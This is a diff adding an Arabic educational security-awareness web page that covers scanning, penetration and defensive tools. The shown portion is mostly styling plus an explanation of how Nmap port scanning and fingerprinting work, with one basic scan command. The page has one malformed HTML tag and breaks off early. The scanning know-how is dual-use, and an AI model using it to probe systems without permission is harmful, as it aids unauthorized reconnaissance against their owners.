@@ -1,0 +1,2946 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🛡️ مختبر الحماية الشامل - فهم الأدوات للحماية منها</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        /* ===== متغيرات التصميم ===== */
+        :root {
+            --primary: #2563eb;
+            --secondary: #10b981;
+            --danger: #ef4444;
+            --warning: #f59e0b;
+            --dark: #0f172a;
+            --darker: #020617;
+            --light: #f8fafc;
+            --terminal: #0d1321;
+            --hacker-green: #00ff41;
+            --hacker-red: #ff003c;
+            --hacker-blue: #60a5fa;
+            --hacker-purple: #8b5cf6;
+            --glass: rgba(255, 255, 255, 0.05);
+            --glass-dark: rgba(0, 0, 0, 0.3);
+        }
+
+        /* ===== إعادة الضبط الأساسية ===== */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background: linear-gradient(135deg, var(--darker), var(--dark));
+            color: var(--light);
+            line-height: 1.8;
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+
+        /* ===== إشعار تحذيري ===== */
+        .warning-banner {
+            background: linear-gradient(90deg, var(--danger), var(--warning));
+            color: white;
+            padding: 15px;
+            text-align: center;
+            border-bottom: 3px solid var(--hacker-red);
+            animation: pulse-warning 2s infinite;
+            position: sticky;
+            top: 0;
+            z-index: 1000;
+            font-weight: bold;
+            box-shadow: 0 5px 15px rgba(239, 68, 68, 0.3);
+        }
+
+        @keyframes pulse-warning {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.8; }
+        }
+
+        /* ===== الهيكل الرئيسي ===== */
+        .container {
+            max-width: 2000px;
+            margin: 0 auto;
+            padding: 20px;
+            display: grid;
+            grid-template-columns: 300px 1fr 450px;
+            gap: 30px;
+            min-height: calc(100vh - 60px);
+        }
+
+        /* ===== الشريط الجانبي ===== */
+        .sidebar {
+            background: var(--glass);
+            backdrop-filter: blur(10px);
+            border-radius: 20px;
+            border: 2px solid rgba(37, 99, 235, 0.3);
+            padding: 25px;
+            overflow-y: auto;
+            position: sticky;
+            top: 90px;
+            height: calc(100vh - 110px);
+            box-shadow: 0 10px 40px rgba(0, 0, 0, 0.5);
+        }
+
+        .logo {
+            text-align: center;
+            margin-bottom: 40px;
+            padding-bottom: 25px;
+            border-bottom: 2px solid rgba(37, 99, 235, 0.3);
+        }
+
+        .logo-icon {
+            font-size: 4rem;
+            color: var(--hacker-green);
+            margin-bottom: 20px;
+            animation: float 3s ease-in-out infinite;
+        }
+
+        @keyframes float {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-10px); }
+        }
+
+        .logo h1 {
+            font-size: 2rem;
+            background: linear-gradient(90deg, var(--primary), var(--hacker-green));
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            margin-bottom: 10px;
+            font-weight: 800;
+        }
+
+        .logo p {
+            color: #94a3b8;
+            font-size: 1rem;
+            line-height: 1.6;
+        }
+
+        /* ===== قائمة الأدوات ===== */
+        .tools-nav {
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+        }
+
+        .tool-category {
+            margin-bottom: 35px;
+        }
+
+        .category-title {
+            color: var(--primary);
+            font-size: 1.2rem;
+            margin-bottom: 20px;
+            padding-bottom: 12px;
+            border-bottom: 1px solid rgba(37, 99, 235, 0.2);
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            font-weight: 600;
+        }
+
+        .tool-item {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+            padding: 18px 20px;
+            margin-bottom: 10px;
+            background: rgba(30, 41, 59, 0.7);
+            border-radius: 15px;
+            border: 1px solid transparent;
+            cursor: pointer;
+            transition: all 0.4s cubic-bezier(0.4, 0, 0.2, 1);
+            color: var(--light);
+            text-decoration: none;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .tool-item::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(37, 99, 235, 0.2), transparent);
+            transition: 0.5s;
+        }
+
+        .tool-item:hover::before {
+            left: 100%;
+        }
+
+        .tool-item:hover {
+            background: rgba(37, 99, 235, 0.2);
+            border-color: var(--primary);
+            transform: translateX(10px) scale(1.02);
+            box-shadow: 0 10px 25px rgba(37, 99, 235, 0.2);
+        }
+
+        .tool-item.active {
+            background: linear-gradient(90deg, rgba(37, 99, 235, 0.3), rgba(5, 150, 105, 0.3));
+            border-color: var(--primary);
+            box-shadow: 0 0 30px rgba(37, 99, 235, 0.4);
+        }
+
+        .tool-icon {
+            width: 30px;
+            text-align: center;
+            font-size: 1.3rem;
+        }
+
+        /* ===== المحتوى الرئيسي ===== */
+        .main-content {
+            background: var(--glass);
+            backdrop-filter: blur(10px);
+            border-radius: 20px;
+            border: 2px solid rgba(37, 99, 235, 0.3);
+            overflow: hidden;
+            box-shadow: 0 10px 40px rgba(0, 0, 0, 0.5);
+        }
+
+        .content-header {
+            background: linear-gradient(90deg, 
+                rgba(37, 99, 235, 0.25), 
+                rgba(5, 150, 105, 0.25));
+            padding: 30px 40px;
+            border-bottom: 2px solid rgba(37, 99, 235, 0.3);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .content-header::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: url('data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 100"><path d="M0,0 L100,0 L100,100 L0,100 Z" fill="none" stroke="rgba(255,255,255,0.1)" stroke-width="2"/></svg>');
+            opacity: 0.1;
+        }
+
+        .content-header h2 {
+            font-size: 2.5rem;
+            color: var(--light);
+            margin-bottom: 15px;
+            font-weight: 700;
+            position: relative;
+        }
+
+        .content-header p {
+            color: #94a3b8;
+            font-size: 1.2rem;
+            position: relative;
+        }
+
+        .content-body {
+            padding: 40px;
+            max-height: calc(100vh - 250px);
+            overflow-y: auto;
+        }
+
+        /* ===== أقسام الأدوات ===== */
+        .tool-section {
+            display: none;
+            animation: fadeInUp 0.6s ease-out;
+        }
+
+        .tool-section.active {
+            display: block;
+        }
+
+        @keyframes fadeInUp {
+            from {
+                opacity: 0;
+                transform: translateY(30px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        /* ===== نظرة عامة على الأداة ===== */
+        .tool-overview {
+            display: grid;
+            grid-template-columns: 2fr 1fr;
+            gap: 40px;
+            margin-bottom: 50px;
+        }
+
+        .tool-info {
+            background: rgba(30, 41, 59, 0.8);
+            border-radius: 20px;
+            padding: 30px;
+            border-left: 6px solid var(--primary);
+            transition: transform 0.3s;
+        }
+
+        .tool-info:hover {
+            transform: translateY(-5px);
+        }
+
+        .tool-info h3 {
+            font-size: 1.8rem;
+            color: var(--hacker-green);
+            margin-bottom: 20px;
+            display: flex;
+            align-items: center;
+            gap: 15px;
+        }
+
+        .tool-stats {
+            background: rgba(30, 41, 59, 0.8);
+            border-radius: 20px;
+            padding: 30px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        .stat-grid {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 20px;
+            margin-top: 20px;
+        }
+
+        .stat-card {
+            background: rgba(15, 23, 42, 0.6);
+            padding: 20px;
+            border-radius: 15px;
+            text-align: center;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            transition: all 0.3s;
+        }
+
+        .stat-card:hover {
+            border-color: var(--primary);
+            transform: scale(1.05);
+        }
+
+        .stat-value {
+            font-size: 2.2rem;
+            font-weight: bold;
+            color: var(--hacker-green);
+            margin-bottom: 8px;
+            text-shadow: 0 0 10px rgba(0, 255, 65, 0.3);
+        }
+
+        .stat-label {
+            color: #94a3b8;
+            font-size: 0.95rem;
+        }
+
+        /* ===== قسم شرح الأداة ===== */
+        .explanation-section {
+            margin-bottom: 50px;
+        }
+
+        .section-title {
+            font-size: 1.8rem;
+            color: var(--primary);
+            margin-bottom: 25px;
+            padding-bottom: 15px;
+            border-bottom: 2px solid rgba(37, 99, 235, 0.3);
+            display: flex;
+            align-items: center;
+            gap: 20px;
+            font-weight: 600;
+        }
+
+        .explanation-content {
+            background: rgba(30, 41, 59, 0.8);
+            border-radius: 20px;
+            padding: 35px;
+            margin-bottom: 30px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        .step-by-step {
+            counter-reset: step;
+            margin: 30px 0;
+        }
+
+        .step {
+            margin-bottom: 25px;
+            padding-left: 60px;
+            position: relative;
+            line-height: 1.9;
+        }
+
+        .step::before {
+            counter-increment: step;
+            content: counter(step);
+            position: absolute;
+            left: 0;
+            top: 0;
+            width: 45px;
+            height: 45px;
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: bold;
+            color: white;
+            font-size: 1.3rem;
+            box-shadow: 0 5px 15px rgba(37, 99, 235, 0.3);
+        }
+
+        /* ===== أمثلة الكود ===== */
+        .code-examples {
+            margin: 40px 0;
+        }
+
+        .code-tabs {
+            display: flex;
+            gap: 15px;
+            margin-bottom: 25px;
+            border-bottom: 2px solid rgba(37, 99, 235, 0.3);
+            padding-bottom: 15px;
+            flex-wrap: wrap;
+        }
+
+        .code-tab {
+            padding: 12px 25px;
+            background: rgba(30, 41, 59, 0.8);
+            border: none;
+            border-radius: 10px;
+            color: var(--light);
+            cursor: pointer;
+            transition: all 0.3s;
+            font-weight: 500;
+            border: 1px solid transparent;
+        }
+
+        .code-tab:hover {
+            background: rgba(37, 99, 235, 0.2);
+            border-color: var(--primary);
+        }
+
+        .code-tab.active {
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            color: white;
+            box-shadow: 0 5px 20px rgba(37, 99, 235, 0.4);
+        }
+
+        .code-block {
+            background: var(--terminal);
+            border-radius: 15px;
+            padding: 35px;
+            font-family: 'Cascadia Code', 'Consolas', 'Monaco', monospace;
+            color: var(--hacker-green);
+            overflow-x: auto;
+            line-height: 1.8;
+            border: 1px solid rgba(0, 255, 65, 0.3);
+            font-size: 1.05rem;
+            box-shadow: inset 0 0 30px rgba(0, 0, 0, 0.5);
+        }
+
+        .code-comment {
+            color: #64748b;
+            font-style: italic;
+        }
+
+        .code-keyword {
+            color: var(--hacker-blue);
+            font-weight: bold;
+        }
+
+        .code-string {
+            color: #f59e0b;
+        }
+
+        .code-function {
+            color: var(--hacker-purple);
+        }
+
+        .code-important {
+            color: var(--danger);
+            font-weight: bold;
+            text-shadow: 0 0 10px rgba(239, 68, 68, 0.3);
+        }
+
+        .code-success {
+            color: var(--hacker-green);
+        }
+
+        /* ===== قسم الحماية ===== */
+        .protection-section {
+            background: linear-gradient(135deg, 
+                rgba(5, 150, 105, 0.15), 
+                rgba(37, 99, 235, 0.15));
+            border-radius: 20px;
+            padding: 40px;
+            margin: 50px 0;
+            border: 2px solid rgba(5, 150, 105, 0.3);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .protection-section::before {
+            content: '🛡️';
+            position: absolute;
+            top: 20px;
+            left: 20px;
+            font-size: 3rem;
+            opacity: 0.1;
+        }
+
+        .protection-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(350px, 1fr));
+            gap: 25px;
+            margin-top: 30px;
+        }
+
+        .protection-card {
+            background: rgba(255, 255, 255, 0.07);
+            border-radius: 15px;
+            padding: 25px;
+            border: 1px solid rgba(5, 150, 105, 0.3);
+            transition: all 0.4s;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .protection-card::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 5px;
+            height: 100%;
+            background: linear-gradient(180deg, var(--secondary), var(--primary));
+        }
+
+        .protection-card:hover {
+            transform: translateY(-10px);
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.3);
+            border-color: var(--primary);
+        }
+
+        .protection-card.danger {
+            border-color: var(--danger);
+            background: rgba(239, 68, 68, 0.1);
+        }
+
+        .protection-card.danger::before {
+            background: linear-gradient(180deg, var(--danger), var(--warning));
+        }
+
+        .protection-card.warning {
+            border-color: var(--warning);
+            background: rgba(245, 158, 11, 0.1);
+        }
+
+        .protection-card.warning::before {
+            background: linear-gradient(180deg, var(--warning), #fbbf24);
+        }
+
+        /* ===== الطرفية التفاعلية ===== */
+        .terminal-panel {
+            background: rgba(15, 23, 42, 0.95);
+            border-radius: 20px;
+            border: 2px solid rgba(0, 255, 65, 0.3);
+            overflow: hidden;
+            box-shadow: 0 10px 40px rgba(0, 0, 0, 0.5);
+            display: flex;
+            flex-direction: column;
+            position: sticky;
+            top: 90px;
+            height: calc(100vh - 110px);
+        }
+
+        .terminal-header {
+            background: linear-gradient(90deg, #001a00, #003300);
+            padding: 20px 30px;
+            border-bottom: 2px solid var(--hacker-green);
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .terminal-title {
+            color: var(--hacker-green);
+            font-family: 'Cascadia Code', 'Consolas', monospace;
+            font-size: 1.4rem;
+            display: flex;
+            align-items: center;
+            gap: 15px;
+            font-weight: 600;
+        }
+
+        .terminal-controls {
+            display: flex;
+            gap: 10px;
+        }
+
+        .terminal-btn {
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+            cursor: pointer;
+        }
+
+        .terminal-btn.close { background: #ff5f56; }
+        .terminal-btn.minimize { background: #ffbd2e; }
+        .terminal-btn.maximize { background: #27ca3f; }
+
+        .terminal-body {
+            flex: 1;
+            padding: 25px;
+            overflow-y: auto;
+            font-family: 'Cascadia Code', 'Consolas', 'Monaco', monospace;
+            font-size: 1.1rem;
+            line-height: 1.7;
+            background: rgba(0, 8, 0, 0.95);
+            background-image: 
+                linear-gradient(rgba(0, 255, 65, 0.03) 1px, transparent 1px),
+                linear-gradient(90deg, rgba(0, 255, 65, 0.03) 1px, transparent 1px);
+            background-size: 20px 20px;
+        }
+
+        .terminal-line {
+            margin-bottom: 15px;
+            animation: typeIn 0.1s forwards;
+            opacity: 0;
+            animation-delay: calc(var(--line-index) * 100ms);
+        }
+
+        @keyframes typeIn {
+            to { opacity: 1; }
+        }
+
+        .terminal-prompt {
+            color: var(--hacker-green);
+            font-weight: bold;
+        }
+
+        .terminal-command {
+            color: var(--hacker-blue);
+            font-weight: 500;
+        }
+
+        .terminal-output {
+            color: #94a3b8;
+        }
+
+        .terminal-success {
+            color: var(--secondary);
+            font-weight: bold;
+        }
+
+        .terminal-error {
+            color: var(--danger);
+            font-weight: bold;
+        }
+
+        .terminal-warning {
+            color: var(--warning);
+        }
+
+        .terminal-info {
+            color: var(--hacker-blue);
+        }
+
+        .cursor {
+            display: inline-block;
+            width: 10px;
+            height: 1.3em;
+            background-color: var(--hacker-green);
+            margin-left: 5px;
+            animation: blink 1s infinite;
+            vertical-align: middle;
+            box-shadow: 0 0 10px var(--hacker-green);
+        }
+
+        @keyframes blink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0; }
+        }
+
+        /* ===== الأدوات التفاعلية ===== */
+        .interactive-tools {
+            background: rgba(30, 41, 59, 0.8);
+            border-radius: 20px;
+            padding: 30px;
+            margin-top: 40px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        .tool-buttons {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 20px;
+            margin-top: 25px;
+        }
+
+        .interactive-btn {
+            padding: 18px;
+            background: rgba(37, 99, 235, 0.15);
+            border: 2px solid var(--primary);
+            border-radius: 12px;
+            color: var(--primary);
+            cursor: pointer;
+            transition: all 0.4s cubic-bezier(0.4, 0, 0.2, 1);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            font-weight: 600;
+            font-size: 1.1rem;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .interactive-btn::before {
+            content: '';
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            width: 0;
+            height: 0;
+            background: rgba(37, 99, 235, 0.3);
+            border-radius: 50%;
+            transform: translate(-50%, -50%);
+            transition: width 0.6s, height 0.6s;
+        }
+
+        .interactive-btn:hover::before {
+            width: 300px;
+            height: 300px;
+        }
+
+        .interactive-btn:hover {
+            background: var(--primary);
+            color: white;
+            transform: translateY(-5px) scale(1.05);
+            box-shadow: 0 15px 30px rgba(37, 99, 235, 0.4);
+        }
+
+        .interactive-btn.danger {
+            background: rgba(239, 68, 68, 0.15);
+            border-color: var(--danger);
+            color: var(--danger);
+        }
+
+        .interactive-btn.danger:hover {
+            background: var(--danger);
+            color: white;
+        }
+
+        /* ===== مخططات التدفق ===== */
+        .flow-chart {
+            background: rgba(30, 41, 59, 0.8);
+            border-radius: 20px;
+            padding: 30px;
+            margin: 30px 0;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        .flow-step {
+            display: flex;
+            align-items: center;
+            margin: 20px 0;
+            padding: 20px;
+            background: rgba(15, 23, 42, 0.6);
+            border-radius: 15px;
+            border-left: 4px solid var(--primary);
+        }
+
+        .flow-number {
+            width: 50px;
+            height: 50px;
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: bold;
+            color: white;
+            font-size: 1.3rem;
+            margin-left: 20px;
+            flex-shrink: 0;
+        }
+
+        /* ===== تخصيص شريط التمرير ===== */
+        ::-webkit-scrollbar {
+            width: 14px;
+        }
+
+        ::-webkit-scrollbar-track {
+            background: rgba(15, 23, 42, 0.6);
+            border-radius: 10px;
+        }
+
+        ::-webkit-scrollbar-thumb {
+            background: linear-gradient(180deg, var(--primary), var(--secondary));
+            border-radius: 10px;
+            border: 3px solid rgba(15, 23, 42, 0.6);
+            box-shadow: inset 0 0 10px rgba(0, 0, 0, 0.5);
+        }
+
+        ::-webkit-scrollbar-thumb:hover {
+            background: linear-gradient(180deg, var(--secondary), var(--primary));
+        }
+
+        /* ===== الاستجابة للشاشات ===== */
+        @media (max-width: 1600px) {
+            .container {
+                grid-template-columns: 280px 1fr 400px;
+            }
+        }
+
+        @media (max-width: 1400px) {
+            .container {
+                grid-template-columns: 280px 1fr;
+            }
+            
+            .terminal-panel {
+                display: none;
+            }
+        }
+
+        @media (max-width: 1200px) {
+            .tool-overview {
+                grid-template-columns: 1fr;
+            }
+            
+            .protection-grid {
+                grid-template-columns: 1fr;
+            }
+        }
+
+        @media (max-width: 1024px) {
+            .container {
+                grid-template-columns: 1fr;
+                padding: 15px;
+            }
+            
+            .sidebar {
+                height: auto;
+                position: static;
+                margin-bottom: 20px;
+            }
+            
+            .terminal-panel {
+                display: block;
+                height: 500px;
+                position: static;
+                margin-top: 20px;
+            }
+        }
+
+        @media (max-width: 768px) {
+            .content-header h2 {
+                font-size: 1.8rem;
+            }
+            
+            .content-header p {
+                font-size: 1rem;
+            }
+            
+            .tool-info h3 {
+                font-size: 1.5rem;
+            }
+            
+            .section-title {
+                font-size: 1.5rem;
+            }
+            
+            .code-tabs {
+                overflow-x: auto;
+                flex-wrap: nowrap;
+            }
+        }
+
+        @media (max-width: 480px) {
+            .content-body {
+                padding: 20px;
+            }
+            
+            .tool-info, .tool-stats {
+                padding: 20px;
+            }
+            
+            .protection-section {
+                padding: 25px;
+            }
+            
+            .interactive-btn {
+                padding: 15px;
+                font-size: 1rem;
+            }
+        }
+    </style>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+</head>
+<body>
+    <!-- إشعار تحذيري -->
+    <div class="warning-banner">
+        ⚠️ تحذير هام: هذا النظام للأغراض التعليمية والتوعية الأمنية فقط. استخدام تقنيات الاختراق دون إذن يعتبر جريمة يعاقب عليها القانون. كن مسؤولاً واستخدم هذه المعرفة لحماية نفسك والآخرين.
+    </div>
+
+    <div class="container">
+        <!-- الشريط الجانبي -->
+        <aside class="sidebar">
+            <div class="logo">
+                <div class="logo-icon">
+                    <i class="fas fa-shield-alt"></i>
+                </div>
+                <h1>مختبر الحماية الشامل</h1>
+                <p>فهم الأدوات السيبرانية لبناء دفاعات أقوى. تعلم كيف تعمل الأدوات وكيف تحمي نفسك منها.</p>
+            </div>
+
+            <!-- أدوات المسح والاستكشاف -->
+            <div class="tool-category">
+                <h3 class="category-title">
+                    <i class="fas fa-search"></i>
+                    أدوات المسح والاستكشاف
+                </h3>
+                <div class="tools-nav">
+                    <div class="tool-item active" data-tool="nmap">
+                        <div class="tool-icon">
+                            <i class="fas fa-bullseye"></i>
+                        </div>
+                        <span>Nmap - مسح المنافذ</span>
+                    </div>
+                    <div class="tool-item" data-tool="wireshark">
+                        <div class="tool-icon">
+                            <i class="fas fa-network-wired"></i>
+                        </div>
+                        <span>Wireshark - تحليل الشبكات</span>
+                    </div>
+                    <div class="tool-item" data-tool="whois">
+                        <div class="tool-icon">
+                            <i class="fas fa-globe"></i>
+                        </div>
+                        <span>WHOIS - معلومات النطاقات</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- أدوات اختبار الاختراق -->
+            <div class="tool-category">
+                <h3 class="category-title">
+                    <i class="fas fa-crosshairs"></i>
+                    أدوات اختبار الاختراق
+                </h3>
+                <div class="tools-nav">
+                    <div class="tool-item" data-tool="metasploit">
+                        <div class="tool-icon">
+                            <i class="fas fa-rocket"></i>
+                        </div>
+                        <span>Metasploit - إطار الاستغلال</span>
+                    </div>
+                    <div class="tool-item" data-tool="hydra">
+                        <div class="tool-icon">
+                            <i class="fas fa-key"></i>
+                        </div>
+                        <span>Hydra - هجوم القوة</span>
+                    </div>
+                    <div class="tool-item" data-tool="sqlmap">
+                        <div class="tool-icon">
+                            <i class="fas fa-database"></i>
+                        </div>
+                        <span>SQLMap - حقن SQL</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- أدوات التحليل -->
+            <div class="tool-category">
+                <h3 class="category-title">
+                    <i class="fas fa-chart-bar"></i>
+                    أدوات التحليل
+                </h3>
+                <div class="tools-nav">
+                    <div class="tool-item" data-tool="john">
+                        <div class="tool-icon">
+                            <i class="fas fa-unlock"></i>
+                        </div>
+                        <span>John - كسر التجزئة</span>
+                    </div>
+                    <div class="tool-item" data-tool="hashcat">
+                        <div class="tool-icon">
+                            <i class="fas fa-microchip"></i>
+                        </div>
+                        <span>Hashcat - كسر سريع</span>
+                    </div>
+                    <div class="tool-item" data-tool="maltego">
+                        <div class="tool-icon">
+                            <i class="fas fa-sitemap"></i>
+                        </div>
+                        <span>Maltego - جمع المعلومات</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- أدوات الحماية -->
+            <div class="tool-category">
+                <h3 class="category-title">
+                    <i class="fas fa-shield-alt"></i>
+                    أدوات الحماية
+                </h3>
+                <div class="tools-nav">
+                    <div class="tool-item" data-tool="snort">
+                        <div class="tool-icon">
+                            <i class="fas fa-shield-virus"></i>
+                        </div>
+                        <span>Snort - اكتشاف التسلل</span>
+                    </div>
+                    <div class="tool-item" data-tool="fail2ban">
+                        <div class="tool-icon">
+                            <i class="fas fa-ban"></i>
+                        </div>
+                        <span>Fail2Ban - حظر IPs</span>
+                    </div>
+                    <div class="tool-item" data-tool="nessus">
+                        <div class="tool-icon">
+                            <i class="fas fa-search-plus"></i>
+                        </div>
+                        <span>Nessus - فحص الثغرات</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- قسم التعليمات -->
+            <div class="tool-category">
+                <h3 class="category-title">
+                    <i class="fas fa-graduation-cap"></i>
+                    كيف تستخدم النظام؟
+                </h3>
+                <div style="background: rgba(30, 41, 59, 0.7); padding: 20px; border-radius: 15px; margin-top: 10px;">
+                    <p style="color: #94a3b8; font-size: 0.9rem; line-height: 1.6;">
+                        1. اختر أداة من القائمة<br>
+                        2. اقرأ الشرح التفصيلي<br>
+                        3. شاهد الأمثلة العملية<br>
+                        4. تعلم طرق الحماية<br>
+                        5. جرب المحاكاة التفاعلية
+                    </p>
+                </div>
+            </div>
+        </aside>
+
+        <!-- المحتوى الرئيسي -->
+        <main class="main-content">
+            <div class="content-header">
+                <h2 id="toolTitle">Nmap - أداة مسح المنافذ</h2>
+                <p id="toolSubtitle">فهم كيفية عملها وكيف تحمي نفسك منها - أداة مسح الشبكات الأكثر شهرة</p>
+            </div>
+
+            <div class="content-body">
+                <!-- قسم Nmap -->
+                <div id="nmap-section" class="tool-section active">
+                    <div class="tool-overview">
+                        <div class="tool-info">
+                            <h3>🔍 ما هي أداة Nmap؟</h3>
+                            <p>Nmap (Network Mapper) هي أداة مسح شبكات مجانية ومفتوحة المصدر تم تطويرها بواسطة Gordon Lyon (المعروف باسم Fyodor). تستخدم لاكتشاف الأجهزة والخدمات على شبكة كمبيوتر، وبالتالي إنشاء "خريطة" للشبكة. يمكنها تحديد المضيفين المتاحين على الشبكة، والخدمات التي يقدمونها (إصدار التطبيق)، وأنظمة التشغيل التي يعملون عليها، وأنواع جدران الحماية المستخدمة، والعديد من الميزات الأخرى.</p>
+                            <p style="margin-top: 15px;">Nmap تعمل عن طريق إرسال حزم شبكة مخصصة إلى الأهداف ثم تحليل الردود. تدعم تقنيات مسح متعددة بما في ذلك مسح TCP وUDP وICMP، ويمكنها اكتشاف الآلاف من المنافذ على مضيف واحد أو مسح آلاف المضيفين في وقت واحد.</p>
+                        </div>
+                        <div class="tool-stats">
+                            <h4>📊 إحصائيات Nmap</h4>
+                            <div class="stat-grid">
+                                <div class="stat-card">
+                                    <div class="stat-value">23+</div>
+                                    <div class="stat-label">سنة من التطوير</div>
+                                </div>
+                                <div class="stat-card">
+                                    <div class="stat-value">65535</div>
+                                    <div class="stat-label">منفذ يمكن مسحه</div>
+                                </div>
+                                <div class="stat-card">
+                                    <div class="stat-value">10+</div>
+                                    <div class="stat-label">أنواع مسح مختلفة</div>
+                                </div>
+                                <div class="stat-card">
+                                    <div class="stat-value">100%</div>
+                                    <div class="stat-label">مجانية ومفتوحة</div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="explanation-section">
+                        <h3 class="section-title">
+                            <i class="fas fa-cogs"></i>
+                            كيف يعمل Nmap تقنياً؟ - شرح مفصل
+                        </h3>
+                        <div class="explanation-content">
+                            <div class="step-by-step">
+                                <div class="step">
+                                    <strong>الخطوة 1: إرسال حزم الاستكشاف</strong><br>
+                                    يرسل Nmap حزم شبكة خاصة إلى الأهداف المحددة ثم يحلل الردود. الأنواع الرئيسية للحزم:
+                                    <ul style="margin-top: 10px; padding-right: 20px;">
+                                        <li><strong>TCP SYN Scan (-sS):</strong> يرسل حزمة SYN وينتظر رد SYN-ACK. إذا وصل رد SYN-ACK، فإن المنفذ مفتوح.</li>
+                                        <li><strong>TCP Connect Scan (-sT):</strong> يكمل اتصال TCP ثلاثي الاتجاهات بالكامل.</li>
+                                        <li><strong>UDP Scan (-sU):</strong> يرسل حزم UDP إلى المنافذ المستهدفة.</li>
+                                        <li><strong>Ping Sweep (-sn):</strong> يكتشف المضيفين النشطين باستخدام ICMP echo requests.</li>
+                                        <li><strong>ACK Scan (-sA):</strong]>
+                                </div>
+                                <div class="step">
+                                    <strong>الخطوة 2: تحليل الردود وتصنيف المنافذ</strong><br>
+                                    بناءً على ردود المضيفين، يصنف Nmap المنافذ إلى أربع حالات رئيسية:
+                                    <ul style="margin-top: 10px; padding-right: 20px;">
+                                        <li><span style="color: var(--secondary); font-weight: bold;">● مفتوح (Open):</span> الخدمة تقبل الاتصالات على هذا المنفذ.</li>
+                                        <li><span style="color: var(--danger); font-weight: bold;">● مغلق (Closed):</span> لا توجد خدمة تستمع على هذا المنفذ.</li>
+                                        <li><span style="color: var(--warning); font-weight: bold;">● مفلتر (Filtered):</span> جدار حماية أو مرشح يحجب الوصول إلى المنفذ.</li>
+                                        <li><span style="color: #94a3b8; font-weight: bold;">● غير مفلتر (Unfiltered):</span> المنفذ يمكن الوصول إليه لكن Nmap لا يعرف إذا كان مفتوحاً أو مغلقاً.</li>
+                                    </ul>
+                                </div>
+                                <div class="step">
+                                    <strong>الخطوة 3: جمع المعلومات الإضافية (Fingerprinting)</strong><br>
+                                    Nmap يمكنه اكتشاف معلومات متقدمة عن النظام المستهدف:
+                                    <ul style="margin-top: 10px; padding-right: 20px;">
+                                        <li><strong>إصدار الخدمة (-sV):</strong> يحاول تحديد إصدار البرنامج الذي يعمل على المنفذ.</li>
+                                        <li><strong>نظام التشغيل (-O):</strong> يحاول تحديد نظام التشغيل المستخدم.</li>
+                                        <li><strong>جهاز الشبكة:</strong> يمكنه التمييز بين أنواع مختلفة من الأجهزة.</li>
+                                        <li><strong>وقت الاستجابة:</strong> يستخدم لتقدير المسافة والازدحام على الشبكة.</li>
+                                    </ul>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="code-examples">
+                        <h3 class="section-title">
+                            <i class="fas fa-code"></i>
+                            أمثلة استخدام Nmap - من الأساسي إلى المتقدم
+                        </h3>
+                        <div class="code-tabs">
+                            <button class="code-tab active" data-tab="nmap-basic">الأساسيات</button>
+                            <button class="code-tab" data-tab="nmap-advanced">المستوى المتوسط</button>
+                            <button class="code-tab" data-tab="nmap-expert">المستوى المتقدم</button>
+                            <button class="code-tab" data-tab="nmap-scripts">سكريبتات NSE</button>
+                        </div>
+                        
+                        <div id="nmap-basic" class="code-block active-tab">
+<span class="code-comment"># ============ أساسيات Nmap ============</span><br>
+<br>
+<span class="code-comment"># المسح الأساسي لعنوان IP واحد:</span><br>
+$ nmap 192.168.1.1<br>
+<br>
